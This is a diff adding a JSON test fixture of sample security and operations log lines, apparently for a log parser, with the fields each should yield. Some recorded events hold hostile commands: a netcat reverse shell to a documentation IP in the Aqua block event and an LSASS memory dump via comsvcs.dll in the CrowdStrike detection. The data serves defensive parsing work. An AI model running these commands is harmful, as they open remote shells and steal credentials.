@@ -1,0 +1,155 @@
+[
+  {
+    "label": "chef-inspec-json",
+    "line": "{\"platform\":{\"name\":\"ubuntu\",\"release\":\"22.04\"},\"profiles\":[{\"name\":\"cis-ubuntu2204-level1-server\",\"title\":\"CIS Ubuntu Linux 22.04 LTS Benchmark Level 1 - Server\",\"maintainer\":\"Chef Software, Inc.\",\"copyright\":\"Chef Software, Inc.\",\"license\":\"Proprietary, All rights reserved\",\"summary\":\"CIS Ubuntu Linux 22.04 LTS Benchmark\",\"version\":\"1.0.0\",\"supports\":[{\"platform\":\"ubuntu\"}],\"controls\":[{\"id\":\"cis-1.1.1.1\",\"title\":\"Ensure cramfs kernel module is not available\",\"desc\":\"The cramfs filesystem type is a compressed read-only Linux filesystem.\",\"impact\":0.5,\"refs\":[{\"url\":\"https://www.cisecurity.org/benchmark/ubuntu_linux\"}],\"tags\":{\"severity\":\"medium\",\"cis_id\":\"1.1.1.1\",\"cis_level\":1},\"code\":\"control 'cis-1.1.1.1' do\\n  impact 0.5\\nend\\n\",\"source_location\":{\"ref\":\"controls/section1.rb\",\"line\":14},\"results\":[{\"status\":\"passed\",\"code_desc\":\"Kernel Module cramfs is not loaded\",\"run_time\":0.031428,\"start_time\":\"2026-08-08T03:15:02+00:00\"}]},{\"id\":\"cis-5.2.2\",\"title\":\"Ensure permissions on SSH private host key files are configured\",\"desc\":\"An SSH private key is one of two files used in SSH public key authentication.\",\"impact\":0.7,\"refs\":[],\"tags\":{\"severity\":\"high\",\"cis_id\":\"5.2.2\",\"cis_level\":1},\"code\":\"control 'cis-5.2.2' do\\n  impact 0.7\\nend\\n\",\"source_location\":{\"ref\":\"controls/section5.rb\",\"line\":88},\"results\":[{\"status\":\"failed\",\"code_desc\":\"File /etc/ssh/ssh_host_rsa_key mode should cmp == '0600'\",\"message\":\"\\nexpected: 0600\\n     got: 0644\\n\",\"run_time\":0.017211,\"start_time\":\"2026-08-08T03:15:04+00:00\"}]}],\"groups\":[{\"id\":\"controls/section1.rb\",\"controls\":[\"cis-1.1.1.1\"]}],\"attributes\":[],\"sha256\":\"1a44ba0ee2b1e5b4d0a03d8e5b1f0f8ff0cd7bd6f21ee8f0a3c6d7a5c1e4b902\",\"status\":\"loaded\"}],\"statistics\":{\"duration\":4.921183},\"version\":\"5.22.29\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "crowdstrike-falcon-json",
+    "line": "{\"metadata\":{\"customerIDString\":\"9b1a4c2f8e7d4b6a9c0d1e2f3a4b5c6d\",\"offset\":1841772,\"eventType\":\"DetectionSummaryEvent\",\"eventCreationTime\":1786198931000,\"version\":\"1.0\"},\"event\":{\"ProcessStartTime\":1786198901,\"ProcessEndTime\":0,\"ProcessId\":288230376151812350,\"ParentProcessId\":288230376151800000,\"ComputerName\":\"FIN-WKS-0421\",\"UserName\":\"a.reyes\",\"DetectName\":\"Credential Theft via LSASS Memory Dump\",\"DetectDescription\":\"A process created a memory dump of lsass.exe. This is commonly used to steal credentials. Review the process tree.\",\"Severity\":4,\"SeverityName\":\"High\",\"FileName\":\"rundll32.exe\",\"FilePath\":\"\\\\Device\\\\HarddiskVolume2\\\\Windows\\\\System32\",\"CommandLine\":\"rundll32.exe C:\\\\Windows\\\\System32\\\\comsvcs.dll, MiniDump 692 C:\\\\Users\\\\Public\\\\lsass.dmp full\",\"ParentImageFileName\":\"\\\\Device\\\\HarddiskVolume2\\\\Windows\\\\System32\\\\cmd.exe\",\"ParentCommandLine\":\"\\\"C:\\\\Windows\\\\system32\\\\cmd.exe\\\" /c dump.bat\",\"MD5String\":\"9c1b0ff6f0a97e5a4c2b3d4e5f60718a\",\"SHA1String\":\"4d1e2f3a4b5c6d7e8f90a1b2c3d4e5f60718293a\",\"SHA256String\":\"3b7c8d9e0f1a2b3c4d5e6f708192a3b4c5d6e7f8091a2b3c4d5e6f708192a3b4\",\"MachineDomain\":\"CORP\",\"FalconHostLink\":\"https://falcon.crowdstrike.com/activity/detections/detail/2a9f/ldt:9b1a4c2f:38654705664\",\"SensorId\":\"9b1a4c2f8e7d4b6a9c0d1e2f3a4b5c6d\",\"DetectId\":\"ldt:9b1a4c2f8e7d4b6a9c0d1e2f3a4b5c6d:38654705664\",\"LocalIP\":\"10.42.7.61\",\"PatternDispositionDescription\":\"Prevention, process was blocked from execution.\",\"PatternDispositionValue\":2048,\"Tactic\":\"Credential Access\",\"Technique\":\"OS Credential Dumping\",\"Objective\":\"Gain Access\",\"GrandparentImageFileName\":\"\\\\Device\\\\HarddiskVolume2\\\\Windows\\\\explorer.exe\"}}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "10.42.7.61"
+  },
+  {
+    "label": "parseArubaClearPassJson",
+    "line": "{\"timestamp\":\"2026-08-08T14:19:44Z\",\"username\":\"j.rivera\",\"mac_address\":\"b8:27:eb:5a:11:c3\",\"auth_status\":\"REJECT\",\"service_name\":\"Corp Wired 802.1X Wired\",\"enforcement_profile\":\"Corp-Quarantine-VLAN-999\",\"role_name\":\"[Deny Access Profile]\",\"auth_method\":\"EAP-TLS\",\"auth_source\":\"AD:corp.example.com\",\"nas_ip_address\":\"10.20.1.7\",\"nas_port_id\":\"GigabitEthernet1/0/14\",\"client_ip\":\"10.32.9.44\",\"error_code\":\"9002\",\"alerts\":\"Client certificate expired\",\"posture_status\":\"UNKNOWN\",\"endpoint_device_category\":\"Computer\",\"cppm_node\":\"cppm-pub-01.corp.example.com\"}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "10.32.9.44"
+  },
+  {
+    "label": "parseKubeauditJson",
+    "line": "{\"AuditResultName\":\"AllowPrivilegeEscalationNil\",\"Container\":\"payments-api\",\"ResourceApiVersion\":\"apps/v1\",\"ResourceKind\":\"Deployment\",\"ResourceName\":\"payments-api\",\"ResourceNamespace\":\"prod-payments\",\"level\":\"error\",\"msg\":\"allowPrivilegeEscalation not set which allows privilege escalation\",\"time\":\"2026-08-08T14:05:12Z\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseNewRelicSecurityJson",
+    "line": "{\"account_id\":3512345,\"account_name\":\"Acme Production\",\"closed_violations_count\":{\"critical\":0,\"warning\":0},\"condition_family_id\":1122334,\"condition_id\":98765,\"condition_name\":\"Checkout API error rate above 5%\",\"current_state\":\"open\",\"details\":\"Error percentage > 5.0% for at least 5 minutes on 'checkout-api'\",\"duration\":5,\"event_type\":\"INCIDENT\",\"incident_acknowledge_url\":\"https://alerts.newrelic.com/accounts/3512345/incidents/456789/acknowledge\",\"incident_id\":456789,\"incident_url\":\"https://alerts.newrelic.com/accounts/3512345/incidents/456789\",\"open_violations_count\":{\"critical\":1,\"warning\":0},\"owner\":\"\",\"policy_name\":\"Production Critical\",\"policy_url\":\"https://alerts.newrelic.com/accounts/3512345/policies/1122334\",\"runbook_url\":\"https://runbooks.example.com/checkout-api\",\"severity\":\"CRITICAL\",\"targets\":[{\"id\":\"9f8e7d6c\",\"name\":\"checkout-api\",\"link\":\"https://rpm.newrelic.com/accounts/3512345/applications/55667788\",\"labels\":{},\"product\":\"APM\",\"type\":\"Application\"}],\"timestamp\":1786199520000,\"timestamp_utc_string\":\"2026-08-08, 14:32 UTC\",\"version\":\"1.0\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseTrellixATDJson",
+    "line": "{\"Summary\":{\"JobId\":88213,\"TaskId\":154902,\"MalwareName\":\"GenericRXAA-AA!9C1B0FF6F0A9\",\"Subject\":{\"Name\":\"invoice_08082026.exe\",\"Type\":\"PE32 executable (GUI) Intel 80386, for MS Windows\",\"md5\":\"9c1b0ff6f0a97e5a4c2b3d4e5f60718a\",\"sha1\":\"4d1e2f3a4b5c6d7e8f90a1b2c3d4e5f60718293a\",\"sha256\":\"3b7c8d9e0f1a2b3c4d5e6f708192a3b4c5d6e7f8091a2b3c4d5e6f708192a3b4\",\"size\":\"245760\",\"Timestamp\":\"2026-08-08 13:57:04\",\"parent_archive\":\"\"},\"Verdict\":{\"Severity\":\"5\",\"Description\":\"Malicious\"},\"Selectors\":[{\"Engine\":\"Gateway Anti-Malware\",\"MalwareName\":\"BehavesLike.Win32.Dropper.dc\",\"Severity\":\"5\"},{\"Engine\":\"Anti-Malware\",\"MalwareName\":\"GenericRXAA-AA!9C1B0FF6F0A9\",\"Severity\":\"5\"}],\"Osversion\":\"Windows 10 64-bit SP0\",\"Ips\":[{\"Ipv4\":\"203.0.113.190\",\"Port\":\"443\"}],\"Urls\":[{\"Url\":\"https://cdn.example-bad.top/gate.php\",\"Type\":\"HTTPS\"}]}}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "snyk",
+    "line": "{\"CVSSv3\":\"CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H\",\"alternativeIds\":[],\"creationTime\":\"2021-02-15T11:07:31.372525Z\",\"credit\":[\"Snyk Security Team\"],\"cvssScore\":9.8,\"description\":\"## Overview\\n[lodash](https://www.npmjs.com/package/lodash) is a modern JavaScript utility library delivering modularity, performance & extras.\\n\\nAffected versions of this package are vulnerable to Prototype Pollution.\\n\",\"disclosureTime\":\"2021-02-15T11:00:00Z\",\"exploit\":\"Proof of Concept\",\"fixedIn\":[\"4.17.21\"],\"functions\":[],\"id\":\"SNYK-JS-LODASH-1040724\",\"identifiers\":{\"CVE\":[\"CVE-2020-8203\"],\"CWE\":[\"CWE-1321\"],\"GHSA\":[\"GHSA-p6mc-m468-83gg\"]},\"language\":\"js\",\"modificationTime\":\"2022-02-01T13:00:00Z\",\"moduleName\":\"lodash\",\"packageManager\":\"npm\",\"packageName\":\"lodash\",\"patches\":[],\"publicationTime\":\"2021-02-15T12:00:00Z\",\"references\":[{\"title\":\"GitHub Commit\",\"url\":\"https://github.com/lodash/lodash/commit/c4847ebe7d14540bb28a8b932a9ce1b9ecbfee1a\"}],\"semver\":{\"vulnerable\":[\"<4.17.21\"]},\"severity\":\"high\",\"severityWithCritical\":\"high\",\"title\":\"Prototype Pollution\",\"from\":[\"corp-webapp@1.4.2\",\"lodash@4.17.15\"],\"upgradePath\":[false,\"lodash@4.17.21\"],\"isUpgradable\":true,\"isPatchable\":false,\"name\":\"lodash\",\"version\":\"4.17.15\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "censys",
+    "line": "{\"ip\":\"203.0.113.42\",\"services\":[{\"port\":22,\"service_name\":\"SSH\",\"transport_protocol\":\"TCP\",\"extended_service_name\":\"SSH\",\"source_ip\":\"167.248.133.42\",\"observed_at\":\"2026-08-06T14:22:31.118Z\",\"ssh\":{\"endpoint_id\":{\"raw\":\"SSH-2.0-OpenSSH_8.9p1 Ubuntu-3ubuntu0.6\",\"protocol_version\":\"2.0\",\"software_version\":\"OpenSSH_8.9p1\"}}},{\"port\":443,\"service_name\":\"HTTP\",\"transport_protocol\":\"TCP\",\"extended_service_name\":\"HTTPS\",\"source_ip\":\"167.248.133.42\",\"observed_at\":\"2026-08-06T14:24:02.771Z\",\"tls\":{\"version_selected\":\"TLSv1_3\",\"certificates\":{\"leaf_data\":{\"subject_dn\":\"CN=portal.example.net\",\"issuer_dn\":\"C=US, O=Let's Encrypt, CN=R11\"}}}},{\"port\":3306,\"service_name\":\"MYSQL\",\"transport_protocol\":\"TCP\",\"extended_service_name\":\"MYSQL\",\"source_ip\":\"167.94.146.56\",\"observed_at\":\"2026-08-06T11:05:47.310Z\"}],\"location\":{\"continent\":\"North America\",\"country\":\"United States\",\"country_code\":\"US\",\"postal_code\":\"20147\",\"timezone\":\"America/New_York\",\"coordinates\":{\"latitude\":39.03,\"longitude\":-77.47}},\"autonomous_system\":{\"asn\":14618,\"description\":\"AMAZON-AES\",\"bgp_prefix\":\"203.0.113.0/24\",\"name\":\"AMAZON-AES\",\"country_code\":\"US\"},\"operating_system\":{\"product\":\"Ubuntu\",\"vendor\":\"Canonical\",\"source\":\"OSI_APPLICATION_LAYER\",\"part\":\"o\"},\"dns\":{\"reverse_dns\":{\"names\":[\"ec2-203-0-113-42.compute-1.amazonaws.com\"]}},\"last_updated_at\":\"2026-08-07T09:14:02.451Z\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseKamailioJson",
+    "line": "{\"timestamp\":\"2026-08-07T09:15:44.201+00:00\",\"level\":\"WARN\",\"module\":\"auth\",\"method\":\"REGISTER\",\"status\":\"401\",\"src\":\"203.0.113.130\",\"src-port\":5060,\"call-id\":\"f81d4fae-7dec-11d0-a765-00a0c91e6bf6@203.0.113.130\",\"from\":\"sip:1042@voip.acmecorp.com\",\"to\":\"sip:1042@voip.acmecorp.com\",\"cseq\":\"1 REGISTER\",\"user-agent\":\"Grandstream GXP2170 1.0.11.68\",\"ruri\":\"sip:voip.acmecorp.com\",\"reason\":\"stale nonce\"}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "203.0.113.130"
+  },
+  {
+    "label": "parseAquaSecurityJson",
+    "line": "{\"id\":4471293,\"time\":1786110123,\"category\":\"runtime_policy\",\"type\":\"Runtime Policy\",\"action\":\"Block\",\"result\":1,\"user\":\"root\",\"control\":\"Executables Blacklist\",\"rule\":\"block-netcat\",\"reason\":\"Executable /usr/bin/nc is blacklisted by runtime policy 'prod-container-runtime'\",\"policy_name\":\"prod-container-runtime\",\"image\":\"registry.acme.io/payments/api:1.24.3\",\"imagehash\":\"sha256:7c1f2a9d4b6e8f0a1c3d5e7f9b2a4c6d8e0f1a3b5c7d9e1f3a5b7c9d1e3f5a7b\",\"container_name\":\"payments-api\",\"container_id\":\"9f2c1a4b7d3e5f60718293a4b5c6d7e8f90a1b2c3d4e5f60718293a4b5c6d7e8\",\"host_name\":\"aqua-node-04.acmecorp.com\",\"host_ip\":\"10.42.8.19\",\"vm_location\":\"us-east-1a\",\"process_name\":\"nc\",\"cmd\":\"/usr/bin/nc -e /bin/sh 203.0.113.9 4444\",\"severity\":\"high\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseCiscoIOSJson",
+    "line": "{\"timestamp\":\"2026-08-07T13:55:02.418Z\",\"host\":\"core-sw-01.hq.example.com\",\"facility\":\"SEC_LOGIN\",\"severity\":5,\"mnemonic\":\"LOGIN_SUCCESS\",\"description\":\"Login Success [user: netadmin] [Source: 10.14.2.31] [localport: 22] at 13:55:02 UTC Fri Aug 7 2026\",\"user\":\"netadmin\",\"source_ip\":\"10.14.2.31\",\"seq_no\":194832,\"process\":\"SSH Process\"}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "10.14.2.31"
+  },
+  {
+    "label": "proofpoint-tap-json",
+    "line": "{\"queryEndTime\":\"2026-08-07T17:00:00Z\",\"messagesBlocked\":[{\"GUID\":\"a1b2c3d4-e5f6-4708-91aa-0b1c2d3e4f50\",\"QID\":\"r2FNwRHF004109\",\"ccAddresses\":[],\"clusterId\":\"acme_hosted\",\"completelyRewritten\":true,\"fromAddress\":[\"billing@invoicesecure-mail.com\"],\"headerFrom\":\"\\\"Accounts Payable\\\" <billing@invoicesecure-mail.com>\",\"headerReplyTo\":null,\"impostorScore\":0,\"malwareScore\":100,\"messageID\":\"<20260807T164512.9931@invoicesecure-mail.com>\",\"messageParts\":[{\"contentType\":\"text/plain\",\"disposition\":\"inline\",\"filename\":\"text.txt\",\"md5\":\"5d41402abc4b2a76b9719d911017c592\",\"oContentType\":\"text/plain\",\"sandboxStatus\":\"unsupported\",\"sha256\":\"aa11bb22cc33dd44ee55ff6677889900aabbccddeeff00112233445566778899\"},{\"contentType\":\"application/pdf\",\"disposition\":\"attached\",\"filename\":\"Invoice_88213.pdf\",\"md5\":\"9e107d9d372bb6826bd81d3542a419d6\",\"oContentType\":\"application/pdf\",\"sandboxStatus\":\"threat\",\"sha256\":\"3d2f8b0c9a1e4d5f6789abcdef0123456789abcdef0123456789abcdef012345\"}],\"messageSize\":184320,\"messageTime\":\"2026-08-07T16:45:13Z\",\"modulesRun\":[\"pdr\",\"sandbox\",\"spam\",\"urldefense\"],\"phishScore\":52,\"policyRoutes\":[\"default_inbound\",\"executive_protection\"],\"quarantineFolder\":\"Attachment Defense\",\"quarantineRule\":\"module.sandbox.threat\",\"recipient\":[\"ap@acme.com\"],\"replyToAddress\":[],\"sender\":\"billing@invoicesecure-mail.com\",\"senderIP\":\"203.0.113.66\",\"spamScore\":40,\"subject\":\"Invoice 88213 past due - remittance required\",\"threatsInfoMap\":[{\"campaignID\":\"5f4e3d2c-1b0a-4998-8776-655443322110\",\"classification\":\"malware\",\"threat\":\"3d2f8b0c9a1e4d5f6789abcdef0123456789abcdef0123456789abcdef012345\",\"threatId\":\"3d2f8b0c9a1e4d5f6789abcdef0123456789abcdef0123456789abcdef012345\",\"threatStatus\":\"active\",\"threatTime\":\"2026-08-07T16:45:20Z\",\"threatType\":\"attachment\",\"threatUrl\":\"https://threatinsight.proofpoint.com/#/71165/threat/u/3d2f8b0c9a1e4d5f6789abcdef0123456789abcdef0123456789abcdef012345\"}],\"toAddresses\":[\"ap@acme.com\"],\"xmailer\":null}],\"messagesDelivered\":[],\"clicksBlocked\":[],\"clicksPermitted\":[]}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "203.0.113.66"
+  },
+  {
+    "label": "terrascan-json",
+    "line": "{\"results\":{\"violations\":[{\"rule_name\":\"s3EnforceUserACL\",\"description\":\"S3 bucket Access is Public Read ACL\",\"rule_id\":\"AC_AWS_0001\",\"severity\":\"HIGH\",\"category\":\"S3\",\"resource_name\":\"customer_exports\",\"resource_type\":\"aws_s3_bucket\",\"module_name\":\"root\",\"file\":\"storage/s3.tf\",\"plan_root\":\"./\",\"line\":12},{\"rule_name\":\"unrestrictedIngressAccess\",\"description\":\"Ensure security group does not allow ingress from 0.0.0.0/0 to port 22\",\"rule_id\":\"AC_AWS_0227\",\"severity\":\"MEDIUM\",\"category\":\"Infrastructure Security\",\"resource_name\":\"bastion_sg\",\"resource_type\":\"aws_security_group\",\"module_name\":\"root\",\"file\":\"network/sg.tf\",\"plan_root\":\"./\",\"line\":44}],\"skipped_violations\":null,\"scan_summary\":{\"file/folder\":\"/src/acme-infra/terraform\",\"iac_type\":\"terraform\",\"scanned_at\":\"2026-08-07T12:00:41.123456Z\",\"policies_validated\":612,\"violated_policies\":2,\"low\":0,\"medium\":1,\"high\":1}}}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "snyk-oss-json",
+    "line": "{\"vulnerabilities\":[{\"id\":\"SNYK-JS-LODASH-567746\",\"title\":\"Prototype Pollution\",\"severity\":\"high\",\"packageName\":\"lodash\",\"version\":\"4.17.15\",\"CVSSv3\":\"CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H\",\"cvssScore\":7.3,\"identifiers\":{\"CVE\":[\"CVE-2020-8203\"],\"CWE\":[\"CWE-400\"],\"GHSA\":[\"GHSA-p6mc-m468-83gg\"]},\"fixedIn\":[\"4.17.20\"],\"from\":[\"acme-web@1.0.0\",\"lodash@4.17.15\"],\"upgradePath\":[false,\"lodash@4.17.20\"],\"isUpgradable\":true,\"isPatchable\":false,\"language\":\"js\",\"packageManager\":\"npm\",\"publicationTime\":\"2020-07-15T14:00:00Z\",\"disclosureTime\":\"2020-07-15T14:00:00Z\",\"semver\":{\"vulnerable\":[\"<4.17.20\"]}},{\"id\":\"SNYK-JS-MINIMIST-2429795\",\"title\":\"Prototype Pollution\",\"severity\":\"medium\",\"packageName\":\"minimist\",\"version\":\"1.2.5\",\"cvssScore\":5.6,\"identifiers\":{\"CVE\":[\"CVE-2021-44906\"]},\"fixedIn\":[\"1.2.6\"],\"from\":[\"acme-web@1.0.0\",\"mkdirp@0.5.1\",\"minimist@1.2.5\"],\"language\":\"js\",\"packageManager\":\"npm\",\"semver\":{\"vulnerable\":[\"<1.2.6\"]}}],\"ok\":false,\"dependencyCount\":1284,\"org\":\"acme-eng\",\"policy\":\"# Snyk (https://snyk.io) policy file\\nversion: v1.25.0\\nignore: {}\\npatch: {}\\n\",\"isPrivate\":true,\"licensesPolicy\":null,\"packageManager\":\"npm\",\"projectId\":\"6d2f8a10-3b4c-4d5e-8f60-718293a4b5c6\",\"ignoreSettings\":null,\"summary\":\"2 vulnerable dependency paths\",\"filesystemPolicy\":false,\"filtered\":{\"ignore\":[],\"patch\":[]},\"uniqueCount\":2,\"projectName\":\"acme-web\",\"displayTargetFile\":\"package.json\",\"path\":\"/home/runner/work/acme-web/acme-web\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "pagerduty",
+    "line": "{\"messages\":[{\"id\":\"9f2b7a10-5c3d-11f0-9a1b-0242ac120002\",\"event\":\"incident.trigger\",\"created_on\":\"2026-08-07T18:03:22Z\",\"webhook\":{\"id\":\"PWH0001\",\"name\":\"SIEM forwarder\",\"endpoint_url\":\"https://siem.acme.com/hooks/pd\",\"type\":\"webhook\"},\"incident\":{\"id\":\"PABCDEF\",\"incident_number\":4271,\"created_at\":\"2026-08-07T18:03:21Z\",\"status\":\"triggered\",\"title\":\"High 5xx error rate on payments-api (us-east-1)\",\"html_url\":\"https://acme.pagerduty.com/incidents/PABCDEF\",\"incident_key\":\"e5c1a2f0d3b44e7fa1c2d3e4f5060708\",\"service\":{\"id\":\"PSVC123\",\"name\":\"payments-api\",\"type\":\"service\"},\"urgency\":\"high\",\"assignments\":[{\"at\":\"2026-08-07T18:03:21Z\",\"assignee\":{\"id\":\"PON1234\",\"summary\":\"Marcus Webb\",\"type\":\"user_reference\"}}]}}]}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseCentrifyAuditTrailSyslog",
+    "line": "Aug  8 09:14:02 lnx-payments-04 dad[1902]: INFO  DirectAudit connected to collector aud-collector-01.corp.example.com:5063 for audit installation AuditInstallation1",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseAwsApiGatewayExtJson",
+    "line": "{\"requestId\":\"c6af9ac6-7b61-11e6-9a41-93e8deadbeef\",\"sourceIp\":\"203.0.113.44\",\"requestTime\":\"08/Aug/2026:14:22:31 +0000\",\"requestTimeEpoch\":1786198951000,\"httpMethod\":\"POST\",\"resourcePath\":\"/v1/orders\",\"stage\":\"prod\",\"domainName\":\"api.corp.example.com\",\"status\":\"403\",\"protocol\":\"HTTP/1.1\",\"responseLength\":\"142\",\"userAgent\":\"python-requests/2.32.3\",\"integrationLatency\":\"18\"}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "203.0.113.44"
+  },
+  {
+    "label": "parseAquaRuntimeJson",
+    "line": "{\"name\":\"CVE-2024-3094\",\"description\":\"Malicious code was discovered in the upstream tarballs of xz, starting with version 5.6.0.\",\"registry\":\"Docker Hub\",\"image_repository_name\":\"library/nginx\",\"image_name\":\"docker.io/library/nginx:1.25\",\"resource\":{\"type\":\"package\",\"format\":\"deb\",\"name\":\"liblzma5\",\"version\":\"5.6.0-0.2\",\"arch\":\"amd64\"},\"os\":\"debian\",\"os_version\":\"12\",\"publish_date\":\"2024-03-29\",\"vendor_severity\":\"critical\",\"nvd_severity\":\"critical\",\"nvd_cvss3_score\":10,\"aqua_severity\":\"critical\",\"aqua_score\":10,\"aqua_scoring_system\":\"CVSS V3\",\"aqua_vectors\":\"AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H\",\"fix_version\":\"5.6.1+really5.4.5-1\",\"solution\":\"Upgrade package liblzma5 to version 5.6.1+really5.4.5-1 or later\",\"first_found_date\":\"2026-08-08T14:22:31Z\",\"last_found_date\":\"2026-08-08T14:22:31Z\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "ceph",
+    "line": "2026-08-08 10:14:22.331 7f8e5c1b0700  0 osd.14 8421 _committed_osd_maps marked down 1 additional osd(s)",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "jfrog-xray-json",
+    "line": "{\"issues\":[{\"severity\":\"High\",\"type\":\"security\",\"provider\":\"JFrog\",\"created\":\"2026-08-08T09:14:02Z\",\"summary\":\"Prototype pollution in lodash\",\"cve\":\"CVE-2020-8203\",\"impacted_artifacts\":[{\"name\":\"lodash-4.17.15.tgz\"}],\"components\":[\"npm://lodash:4.17.15\"]}],\"artifacts\":[{\"name\":\"lodash-4.17.15.tgz\",\"path\":\"npm-local/lodash/-/lodash-4.17.15.tgz\",\"sha256\":\"9f2c11ee4a7b48d1b0c3e5a7d9f10b22aa11bb22cc33dd44ee55ff6600112233\"}],\"watch_name\":\"prod-watch\",\"policy_name\":\"block-high-cves\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "trellix-dlp-json",
+    "line": "{\"IncidentId\":\"DLP-2026-44712\",\"ViolatedRuleName\":\"PII - US Social Security Number\",\"PolicyName\":\"Corporate DLP Policy\",\"DetectionDate\":\"2026-08-08T09:14:02Z\",\"UserName\":\"jrivera\",\"FileName\":\"q3-payroll.xlsx\",\"DestinationType\":\"Removable Storage\",\"ActionTaken\":\"Blocked\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  }
+]
